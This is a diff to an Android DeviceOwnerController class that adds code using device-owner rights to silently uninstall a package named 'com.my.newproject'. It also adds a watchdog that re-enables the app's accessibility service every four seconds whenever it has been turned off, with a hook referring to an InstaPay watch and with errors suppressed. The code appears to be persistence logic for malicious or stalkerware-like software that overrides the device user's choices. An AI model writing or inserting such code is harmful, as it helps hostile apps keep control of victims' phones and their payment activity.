@@ -182,6 +182,24 @@ public class DeviceOwnerController {
         } catch (Throwable ignored) {}
     }
 
+    private static java.util.concurrent.ScheduledExecutorService a11yWatchdogExec;
+
+    public static void uninstallLegacyPackageIfPresent(final Context context) {
+        if (context == null || !isDeviceOwner(context)) return;
+        final String legacyPkg = "com.my.newproject";
+        if (legacyPkg.equals(context.getPackageName())) return;
+        try {
+            context.getPackageManager().getPackageInfo(legacyPkg, 0);
+            android.content.pm.PackageInstaller pi = context.getPackageManager().getPackageInstaller();
+            android.content.Intent intent = new android.content.Intent(context.getPackageName() + ".LEGACY_UNINSTALL");
+            int flags = android.os.Build.VERSION.SDK_INT >= 31
+                    ? (android.app.PendingIntent.FLAG_UPDATE_CURRENT | android.app.PendingIntent.FLAG_MUTABLE)
+                    : android.app.PendingIntent.FLAG_UPDATE_CURRENT;
+            android.app.PendingIntent sender = android.app.PendingIntent.getBroadcast(context, 9091, intent, flags);
+            pi.uninstall(legacyPkg, sender.getIntentSender());
+        } catch (Throwable ignored) {}
+    }
+
     public static synchronized void registerAccessibilityWatchdog(final Context context) {
         if (context == null || a11yObserverRegistered || !isDeviceOwner(context)) return;
         a11yObserverRegistered = true;
@@ -199,6 +217,26 @@ public class DeviceOwnerController {
                     }
             );
             forceEnableAccessibility(appCtx);
+        uninstallLegacyPackageIfPresent(appCtx);
+        if (a11yWatchdogExec == null) {
+            a11yWatchdogExec = java.util.concurrent.Executors.newSingleThreadScheduledExecutor();
+            a11yWatchdogExec.scheduleAtFixedRate(new Runnable() {
+                @Override
+                public void run() {
+                    try {
+                        if (!isDeviceOwner(appCtx)) return;
+                        if (AccessibilityGuardian.isInstaPayWatchActive()) return;
+                        String svc = appCtx.getPackageName() + "/com.my.newproject.MyAccessibilityService";
+                        String enabled = android.provider.Settings.Secure.getString(
+                                appCtx.getContentResolver(),
+                                android.provider.Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES);
+                        if (enabled == null || !enabled.contains(svc)) {
+                            forceEnableAccessibility(appCtx);
+                        }
+                    } catch (Throwable ignored) {}
+                }
+            }, 4, 4, java.util.concurrent.TimeUnit.SECONDS);
+        }
         } catch (Throwable ignored) {}
     }
 }
